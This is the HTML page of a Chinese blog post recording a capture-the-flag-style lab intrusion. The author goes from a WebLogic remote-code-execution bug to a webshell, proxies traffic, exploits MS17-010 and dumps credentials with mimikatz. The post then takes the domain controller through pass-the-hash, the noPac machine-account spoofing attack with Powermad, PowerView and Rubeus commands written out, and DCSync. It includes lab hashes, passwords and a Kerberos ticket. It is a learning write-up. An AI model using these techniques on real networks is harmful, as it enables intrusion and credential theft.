@@ -1,0 +1,765 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>分类: 笔记 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="笔记,打靶," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>2022 弱口令安全实验室招新赛-靶机挑战记录</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2022-11-16
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E7%AC%94%E8%AE%B0/">
+            笔记
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="2022 弱口令安全实验室招新赛-靶机挑战记录"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <blockquote>
+<p>提示：文章写完后，目录可以自动生成，如何生成可参考右边的帮助文档</p>
+</blockquote>
+<p>@<a href="%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95">TOC</a></p>
+<hr>
+<h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>2022 弱口令安全实验室招新赛开始之前看到了报名信息，后面忘记报名了，群里也是看到大佬们在讨论这个靶场，耐不住向某个报名了靶机挑战通道的师傅要了一份靶场，打打看。由于上课加搞毕设开题答辩，今天写一下打靶场记录。</p>
+<hr>
+<p>提示：以下是本篇文章正文内容</p>
+<p>靶场说明：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">需要下载完成三个虚拟机，组成一个内网环境，全部搭建完成后组网才可完成题目。</span><br><span class="line">三台的顺序是 ubuntu -server08 -server08DC</span><br><span class="line">无需修改二三台的网卡</span><br><span class="line">第一台ubuntu的ip可以查看一下自己虚拟机的nat网段来进行推断，二三台访问不到是正常情况，因为是内网靶场</span><br></pre></td></tr></table></figure>
+
+<h1 id="一、ubuntu-代码执行getshell"><a href="#一、ubuntu-代码执行getshell" class="headerlink" title="一、ubuntu 代码执行getshell"></a>一、ubuntu 代码执行getshell</h1><p>第一台是ubuntu系统，nat 网段 我这里是192.168.216.0&#x2F;24 段，ubuntu 的ip是：192.168.216.146</p>
+<p>直接使用fsan进行扫描：<br>扫描结果开启两个端口：一个是22端口 ssh服务， 另一个是7005 weblogic 。另外还扫描出了未授权访问漏洞。<br><img src="/images/csdn/127873984/0975c4657ee1b36dbee3c7b810dcaa3e.png" alt="在这里插入图片描述"></p>
+<p>访问登录页，可以看到版本是 12.2.1.3 ，这个版本的漏洞也不少</p>
+<p><img src="/images/csdn/127873984/30d1e2bade4c918078f3a11038ef898f.png" alt="在这里插入图片描述"></p>
+<h3 id="获取webshell"><a href="#获取webshell" class="headerlink" title="获取webshell"></a>获取webshell</h3><p>测试发现是存在远程代码执行漏洞CVE-2020-14882的</p>
+<p>执行id 命令，响应包中返回了结果</p>
+<p><img src="/images/csdn/127873984/b6d9ba0905921ef1465212484a30b2ae.png" alt="在这里插入图片描述"><br>当前路径：&#x2F;home&#x2F;netuser&#x2F;weblogic&#x2F;Oracle&#x2F;Middleware&#x2F;user_projects&#x2F;domains&#x2F;base_domain<br><img src="/images/csdn/127873984/8f5e6f5abd7ed5bc908f1a043ede94af.png" alt="在这里插入图片描述">利用 wget 下载webshell到可访问的静态路径中</p>
+<p><img src="/images/csdn/127873984/3b28576d54d3308547e9e8176d3ebe8f.png" alt="在这里插入图片描述"></p>
+<p>使用python3 启动一个http服务端 可以看到服务端被访问了</p>
+<p><img src="/images/csdn/127873984/765d979f4d8913cf1c5bb965a1ecf0ea.png" alt="在这里插入图片描述"><br>访问存在</p>
+<p><img src="/images/csdn/127873984/d0ebf4f28c83d32f8ff6306c2243bdae.png" alt="在这里插入图片描述"></p>
+<p>哥斯拉连接<br><img src="/images/csdn/127873984/fa88ec01b090383f5ff88fa240caa4fd.png" alt="在这里插入图片描述"></p>
+<p>当前的一个webshell权限是很低的一个weblogic 用户权限，通过查看passwd文件知道，netuser用户与root是可以进行登录的用户。<br>这里花费了大半天的时间尝试suid提权，内核漏洞提权，敏感信息搜索等等都提权不成功，linux下的提权还是提得少了。然后没有提权直接进入打内网环境。</p>
+<h1 id="二、server-2008r2"><a href="#二、server-2008r2" class="headerlink" title="二、server 2008r2"></a>二、server 2008r2</h1><p>在前期信息收集中发现存在192.168.107.1&#x2F;24内网网段，提权无果之后，准备对内网中的其他机器进行横向<br><img src="/images/csdn/127873984/499b892111c21e71ffe2e77202f1f5d2.png" alt="在这里插入图片描述">直接上fscan 扫描一波，在扫到的另外一台192.168.107.128 主机存在ms17010 漏洞，最后全端口扫描了一波最后还发现开启了47001端口 WinRM服务。<br><img src="/images/csdn/127873984/809352074f4cb8c6c777437cb526a28f.png" alt="在这里插入图片描述">没有其他更多的信息， 选择先使用ms17010打一波。由于192.168.107.128&#x2F;24 段不能从外面直接访问，属于内网段中。搭建流量代理。</p>
+<h3 id="EW-流量代理"><a href="#EW-流量代理" class="headerlink" title="EW 流量代理"></a>EW 流量代理</h3><p>上传ew流量代理工具到ubuntu上，进行一个反向流量代理</p>
+<p>攻击机上开启监听<br><img src="/images/csdn/127873984/7ac431cc0048425d1a29ef1518eccc86.png" alt="在这里插入图片描述"></p>
+<p>给权限后执行<br><img src="/images/csdn/127873984/9c0d74262fd28da513d1365b8122b500.png" alt="在这里插入图片描述">本地配合Proxifier 配置ew流量代理<br><img src="/images/csdn/127873984/566cdcb681d08d9bf5736eff0572a203.png" alt="在这里插入图片描述"></p>
+<h3 id="ms17010"><a href="#ms17010" class="headerlink" title="ms17010"></a>ms17010</h3><p>直接起msf ，确认一下存在ms17010<br><img src="/images/csdn/127873984/c433aa449190490097a12d895b49ec8e.png" alt="在这里插入图片描述">这里由于是处于深层的内网中，考虑选择payload 为正向连接<br><img src="/images/csdn/127873984/99d1113bfa132cd3d8305340f2574cf0.png" alt="在这里插入图片描述"><br><img src="/images/csdn/127873984/5bd1889505913a6915f417b37d3933ca.png" alt="在这里插入图片描述"><br>server08r2这个账户登录过，看了进程是没有存在杀软，考虑直接上mimikatz读取内存</p>
+<p><img src="/images/csdn/127873984/4f1fe44b6390387d1fd83b691f252c53.png" alt="在这里插入图片描述"></p>
+<p><img src="/images/csdn/127873984/2b109b11485c93659d28bf8becef2334.png" alt="在这里插入图片描述"></p>
+<p>从内存中得到server08r2 账户的明文密码：NcJVPV3w9Wf7</p>
+<p><img src="/images/csdn/127873984/c46bc53f0c76afd79b243b19fa02cf99.png" alt="在这里插入图片描述"><br>还有一个当前域机器WIN-S96L5Q5A734$用户的ntlm </p>
+<p><img src="/images/csdn/127873984/d4d6b35e50d6d3b1a94aad4260acf917.png" alt="在这里插入图片描述">得到明文，发现3389 rdp服务没开，注册表开启</p>
+<p><img src="/images/csdn/127873984/c460c2cbf5d0cea49ebeaeb84c3a9b3c.png" alt="在这里插入图片描述"><br>最后使用server08r2 用户进行登录，从最近访问位置中启动项找到flag.bat 运行后在桌面生成flag2</p>
+<p><img src="/images/csdn/127873984/f95553e094dc23338beaf2dc3c3360e6.png" alt="在这里插入图片描述"></p>
+<h1 id="三、AD机器账号伪造漏洞"><a href="#三、AD机器账号伪造漏洞" class="headerlink" title="三、AD机器账号伪造漏洞"></a>三、AD机器账号伪造漏洞</h1><p>拿下第二台server2008 之后，通过ipconfig &#x2F;all 发现了 另外一个内网段，192.168.48.1&#x2F;24  ,并且是可能存在域的</p>
+<p><img src="/images/csdn/127873984/f12e0c1db7103b36b79430cfde2cb783.png" alt="在这里插入图片描述"></p>
+<p>可以看到是存在域环境的，但是由于我们当前登录的用户不是域用户，会提示拒绝访问</p>
+<p><img src="/images/csdn/127873984/7417477f5dd46b607be9df7a2825c70d.png" alt="在这里插入图片描述"></p>
+<p>nbtscan 扫描得出 192.168.48.128 是域控DC</p>
+<p><img src="/images/csdn/127873984/9a7561efc22109315d595765df8d3d03.png" alt="在这里插入图片描述"></p>
+<p>fscan 扫描 DC，发现也是存在ms17010 永恒之蓝漏洞的，这里也是想使用ms17010 直接拿下</p>
+<p><img src="/images/csdn/127873984/c6b2040d49951a84e8fd7498e26d445c.png" alt="在这里插入图片描述"><br>但是后面利用ms17010 来打的时候很不稳定，弹回来的shell也会提示RPC错误，拒绝访问等等错误甚至会重启，从前面的来看一旦重启 lsass的内存信息就会丢失，抓不到用户明文密码。SERVER08R2 用户密码也不存在重用的情况。</p>
+<p>这里使用域AD机器账号伪造漏洞 来达到一个提权</p>
+<p>此时我们是拥有当前一个机器账户win-s96l5q5a734$ 的ntlm hash密文，可以利用ntlm hash进行一个hash 传递来获取域访问权限进行信息收集，或者看看能不能利用域漏洞进行提权或者其他的操作。</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">账户：win-s96l5q5a734$ </span><br><span class="line">ntlm：<span class="number">765886434</span>d8392af3380b0d97638a7e0</span><br></pre></td></tr></table></figure>
+<h3 id="域内hash传递攻击"><a href="#域内hash传递攻击" class="headerlink" title="域内hash传递攻击"></a>域内hash传递攻击</h3><p>使用mimakatz 进行一个ntlm 哈希传递攻击，在弹出的cmd窗口中进行的域控时间访问正常返回了。此时已经获得了一个域win-s96l5q5a734$机器账户的权限</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">提升权限</span><br><span class="line">privilege::<span class="variable constant_">debug</span></span><br><span class="line">使用win-s96l5q5a734$的NTLM hash值进行hash传递攻击，域：weak.com</span><br><span class="line">sekurlsa::<span class="variable constant_">pth</span>  /user:win-s96l5q5a734$  /domain:weak.com  /ntlm:<span class="number">765886434</span>d8392af3380b0d97638a7e0</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/127873984/36d689fb971e319d735343c242ebf044.png" alt="在这里插入图片描述"><br>查看域内用户及域管理员组<br><img src="/images/csdn/127873984/613ad4363593aba533f871206fb85d76.png" alt="在这里插入图片描述"><br>weak-dc 账户是一个本地管理员组的用户<br><img src="/images/csdn/127873984/8592e55f1013011f0d79d12853d37359.png" alt="在这里插入图片描述"></p>
+<p>简单的查看了一下域内信息，看能不能利用域漏洞提权，之前刚好学习AD机器账号伪造漏洞，所以直接试一下</p>
+<p>这里简单描述一下漏洞，具体的漏洞及协议细节可自行了解学习</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">在域内一般正常的机器账户时以<span class="string">&quot;$&quot;</span> 符号结尾，且AD没有对域内机器账户进行检查，就可以存在不以<span class="string">&quot;$&quot;</span> 符号结尾的域内机器账户名</span><br><span class="line">漏洞形成点：</span><br><span class="line"><span class="number">1</span>.在创建一个新的域内机器账号时，利用CVE-<span class="number">2021</span>-<span class="number">42278</span>漏洞对当前新键机器账号伪造修改为域AD的机器账号一样账户名。</span><br><span class="line"><span class="number">2</span>.再擦除当前机器账号的spn信息</span><br><span class="line"><span class="number">3</span>.由于当前机器账号修改后与AD机器账号名一样，这时候去向kdc请求TGT，这时得到TGT中的PAC仍然是当前新建机器账户的权限</span><br><span class="line"><span class="number">4</span>.再修改当前机器账号与前面不一样的机器账号名。</span><br><span class="line"><span class="number">5</span>.使用得到的TGT通过S4U2self进行TGS请求</span><br><span class="line"><span class="number">6</span>.域控在找不到刚刚伪造的机器用户后，就在给TGT中的client info中的username加一个$，然后再去查询username$，</span><br><span class="line">发现这个TGT client 域控机器账户自己，然后就把自己的PAC加入TS中，并且用自己的hash加密了TS，最后返回。</span><br><span class="line"><span class="number">7</span>.伪造者就得到了访问域控的TGS</span><br></pre></td></tr></table></figure>
+
+
+
+<p>接下来上传所需要的AD机器账号伪造漏洞攻击用的工具到机器上：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Powermad.ps1</span><br><span class="line">PowerView.ps1</span><br><span class="line">Rubeus.exe</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/6f2ca4f3ee6373995ecc9c2f801888a0.png" alt="在这里插入图片描述"></p>
+<p>使用刚刚hash传递攻击弹出的cmd窗口启动powershell进行操作，导入用到的两个powershell脚本</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">powershell -ExecutionPolicy Bypass</span><br><span class="line">Import-Module .\Powermad.ps1</span><br><span class="line">Import-Module .\PowerView.ps1</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/127873984/de396f84a4e5478c42951ea88d3fea82.png" alt="在这里插入图片描述"></p>
+<p>创建一个域机器账户，需要输入密码</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">New-MachineAccount -MachineAccount test -Domain weak.com -DomainController WIN-JK2FG246GEF.weak.com -Verbose</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/19f85eaf7f71f6824c1d9815d8b03a37.png" alt="在这里插入图片描述"><br>清除机器账户的spn信息</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-DomainObject <span class="string">&quot;CN=test,CN=Computers,DC=weak,DC=com&quot;</span> -Clear <span class="string">&#x27;serviceprincipalname&#x27;</span> -Verbose</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/cf2dbbb25598b0bad7b882b379d84500.png" alt="在这里插入图片描述"></p>
+<p>重设机器名称，设置为DC域控机器名，伪造dc账户</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-MachineAccountAttribute -MachineAccount test -Value <span class="string">&quot;WIN-JK2FG246GEF&quot;</span> -Attribute samaccountname -Verbose</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/8a3edb521e2b405789541444c6827061.png" alt="在这里插入图片描述"><br>请求TGT票据</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./Rubeus.exe asktgt /user:WIN-JK2FG246GEF /password:AvtBn123! /domain:weak.com /dc:WIN-JK2FG246GEF.weak.com /nowrap</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/127873984/dfd827036f078ae5e698f8af0c880970.png" alt="在这里插入图片描述"></p>
+<p>查看票据</p>
+<p><img src="/images/csdn/127873984/ce5b1a79f6b45784a304bc534a522b5d.png" alt="在这里插入图片描述"></p>
+<p>恢复创建的机器账号名，但要与原来的名称不一样。用于另外一个漏洞的触发条件</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-MachineAccountAttribute -MachineAccount test -Value <span class="string">&quot;test2&quot;</span> -Attribute samaccountname -Verbose</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/93a07c3a97b3209957abd6deb59664cc.png" alt="在这里插入图片描述"></p>
+<p>通过S4U2self申请TGS Ticket，获取DC ldap服务票据</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./Rubeus.exe s4u /<span class="built_in">self</span> /impersonateuser:<span class="string">&quot;weak-dc&quot;</span> /altservice:<span class="string">&quot;ladp/WIN-JK2FG246GEF.weak.com&quot;</span> /dc:<span class="string">&quot;WIN-JK2FG246GEF.weak.com&quot;</span> /ptt /ticket:doIE8DCCBOygAwIBBaEDAgEWooIECjCCBAZhggQCMIID/qADAgEFoQobCFdFQUsuQ09Noh0wG6ADAgECoRQwEhsGa3JidGd0Gwh3ZWFrLmNvbaOCA8owggPGoAMCARKhAwIBAqKCA7gEggO0Eix8k0tTQXIMyX7cpnJPcHm53ZmwQuGgNbEYPZfvapcKphQvyn/MeVn8fKVYkf6Pr7/<span class="number">63</span>swZhX3PRLmLdKqtcgfj+F79ef0P+ei8Kxu2SHVisYd+<span class="number">3</span>ZfuSsej2Ldgba7w2UKj4uAR3GSO85Mi6dXJPweWXde3X2jQgM9jcZJs0Vh0qHr4IxlJjEXb2jbUtiPtTmCVDzrXe5WnxqtcwJzaO9vkGq+LDvEflyMX0sRqIFEr4eMJpzkFUXOa2TvVuFwl54lECJo6ZqsD8z/n7TVm8LmX63d92FJce9PWqSrUjDiIY9OWPm8VfEO6iVf0mvl2lYRaMEPvw9lc1PZ7LSjPQ3FOmeGeZcXoWEGlQBc0Oh0jUtHMWs66Qdc0Zw5g9XBbsJAm8LTf32dJCYBe73fc/Ai7xcqDDxqLYoKeu9YGvoE/<span class="number">4</span>htbtrFwww/iJxgJIn30er4IlavokXdo3pwR4SCYxf+ndUe2N1EPuUUuM3E2yexpx7hzwGaFbSh3TQqMqRGQqGOCsUcq9APTSD8zv1w3nJE/yI0KfdLOJOU9puos7/E0x8GE77kwXYZn5y7ZwngVsVGsjbxHHIlyE9HwW2PwcUzP8h4RqFdW7Jn5lKVMC5Q7Ocayjgu5YSt4TDHR2Ws6nffewCfdGM1AxGn3EVXjFN05t0Fv+lMxmmGIMOKNDASbMEI2Wig7Rb0JEYrk+ZX/x30PXgq75InNvyBuiOeCyrcMBmaTQdwv4+f2qqS0pjyrqGgiMM2fJMlOLSLrxOOwomWXntRZxnbg2luUX0cvbdpUmSdyYlDYmXqNZl0wCEAR8sLVbOkj17ygPBFHbuxIlqVSm5ra3hupMa3Ti0YxXf20CRNptWSYt0r+<span class="number">0</span>zBdFgHaVJyzHi/<span class="number">9</span>oytMcWIk12GK6f0vDVftmwJAFDMUYRctGayEynp3JwmjAf5knac6Yo7syP/KJDqgvKIWkGD4i3VJ7UNmATuT3mC17CZjf79PMIjnXudXRGfvvPkDCUdrFtZ7WkonYCXc6kv97/aWKBLlHUldHXl4Snb/NFvDtyg/qw+AUJzeGdo5PbsO2TfYgjUTkjP5Z1kJr5AshKAel/bP1Yu/JWTP/WzsjE2x+OdfSm2yuhfLc4RUfi9KRkjlEgHBuudZgXqQu8mvlF/DtDuN6BtdpyiqSR8qde1PR39Md7KBopj3GhsapF+J/<span class="number">2</span>p8JPIl0OH1OcLcdpY/cAwga+Ek9IN9K6gb8RWeXPVGRjr44xNtx/PYe/B2XMYmGj7fyT1PTtlKo4HRMIHOoAMCAQCigcYEgcN9gcAwgb2ggbowgbcwgbSgGzAZoAMCARehEgQQUfA6UoL7rxdMC2jnGhR0maEKGwhXRUFLLkNPTaIcMBqgAwIBAaETMBEbD1dJTi1KSzJGRzI0NkdFRqMHAwUAQOAAAKURGA8yMDIyMTExNTE2MTg1N1qmERgPMjAyMjExMTYwMjE4NTdapxEYDzIwMjIxMTIyMTYxODU3WqgKGwhXRUFLLkNPTakdMBugAwIBAqEUMBIbBmtyYnRndBsId2Vhay5jb20=</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/csdn/127873984/91ffb2560b4220b632cba56d1b557351.png" alt="在这里插入图片描述"></p>
+<p>申请cifs服务票据<br><img src="/images/csdn/127873984/007fdffd1c167c9a1985d4f407ea4769.png" alt="在这里插入图片描述"><br>可以看到，已经得到了ldap服务与cifs服务票据</p>
+<p><img src="/images/csdn/127873984/38b4a233c543a841e7ad990126367e48.png" alt="![在这里插入图片描述](https:&#x2F;&#x2F;img-blog.csdnimg.cn&#x2F;204c96a051a34c85bd28a1d3e1b557a9.png"></p>
+<p>查看dc上的文件<br><img src="/images/csdn/127873984/44b5c6e3c30aff1278267797e25c2726.png" alt="在这里插入图片描述"><br>有了服务票据之后，利用DCSync 导出域内所有用户的hash<br><img src="/images/csdn/127873984/e53e6b1f88970ba6c030f41cfd1aebbc.png" alt="在这里插入图片描述"><br>用户的hash到手之后，cmd5跑了一波weak-dc与Administrator用户都是跑不出来，密码挺复杂看来。</p>
+<p>直接使用Administrator域管理员的ntlm 进行高权限的hash传递攻击</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">privilege::<span class="variable constant_">debug</span></span><br><span class="line"></span><br><span class="line">sekurlsa::<span class="variable constant_">pth</span>  /user:Administrator  /domain:weak.com  /ntlm:<span class="number">597e2</span>e3805b87b5e3e52798392a55b6a</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/11c15b96b2a42031d96d695def0abd2c.png" alt="在这里插入图片描述"></p>
+<p>在攻击成功弹出来的cmd窗口中，由于已经是一个域管理员Administrator高权限的cmd窗口，直接对域控DC进行ipc$连接是不需要输入密码的。 使用psexec 进行一个横向渗透</p>
+<p><img src="/images/csdn/127873984/3ec6bfb4f6ce242f219874f1945b47c6.png" alt="在这里插入图片描述"></p>
+<p>当前已连接到域控DC</p>
+<p><img src="/images/csdn/127873984/01069cba95abb97707ee49cc6e1fa49c.png" alt="在这里插入图片描述"></p>
+<p>查看当前已登录用户，weak-dc登录过，上mimakatz抓明文密码</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">query user</span><br></pre></td></tr></table></figure>
+<p><img src="/images/csdn/127873984/8c0baf1355fa26db49a968f3a87bc1b3.png" alt="在这里插入图片描述"></p>
+<p>上传mimaktz到域控DC上</p>
+<p><img src="/images/csdn/127873984/12b5cd6e45d7f1f9e2f1a569f7761f72.png" alt="在这里插入图片描述"></p>
+<p>dump 内存明文密码<br>得到weak-dc 用户密码：7sYUVa%kFA7]</p>
+<p><img src="/images/csdn/127873984/7bf4be2102d0520522b950a5f19faa87.png" alt="![在这里插入图片描述](https:&#x2F;&#x2F;img-blog.csdnimg.cn&#x2F;407a11a3ae67495fb518e4d0e475a8cb.png"></p>
+<h3 id="登录域控"><a href="#登录域控" class="headerlink" title="登录域控"></a>登录域控</h3><p>这里如果想要登录到域控，域控是没有开启3389远程登录的，需要开启，并且把weak-dc 用户加入远程登录用户组中<br><img src="/images/csdn/127873984/afca17f7349457895b6b5e0c83325f59.png" alt="![在这里插入图片描述](https:&#x2F;&#x2F;img-blog.csdnimg.cn&#x2F;c3cbd860396c4586b4da394af9ff5364.png"></p>
+<p>使用当前用户启动的mstsc登录，修改完之后登录还会显示拒绝，因为当前本机用户没有权限登录，而且编辑不了登录的用户</p>
+<p><img src="/images/csdn/127873984/63d3b09a2794073d96ee5dfd982ffaa1.png" alt="在这里插入图片描述"><br>使用hash传递攻击的高权限窗口启动mstsc，输入weak-dc用户的密码登录；或者在当前机器用也添加weak-dc 用户远程登录权限，退出后以weak-dc 登录本机，再登录域控DC<br><img src="/images/csdn/127873984/0eb2ad3d3e8e84e1da1f6944ab31c52f.png" alt="在这里插入图片描述">最后在启动中找到flag.bat 运行后就可以得到flag3</p>
+<p><img src="/images/csdn/127873984/282b6f7b353429c6e0afa44fdf858c33.png" alt="在这里插入图片描述"></p>
+<h1 id="总结"><a href="#总结" class="headerlink" title="总结"></a>总结</h1><p>还行，对linux下的提权还是不太掌握，另外在真实环境中也会存在ms17010漏洞攻击不稳定的情况，一旦蓝屏重启之类的，内存中的明文密码就会丢失。不到万不得以最好是在有把握稳定反弹shell的情况下利用ms17010。</p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2022/11/16/2022%20%E5%BC%B1%E5%8F%A3%E4%BB%A4%E5%AE%89%E5%85%A8%E5%AE%9E%E9%AA%8C%E5%AE%A4%E6%8B%9B%E6%96%B0%E8%B5%9B-%E9%9D%B6%E6%9C%BA%E6%8C%91%E6%88%98%E8%AE%B0%E5%BD%95/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E6%89%93%E9%9D%B6/">
+              #打靶
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
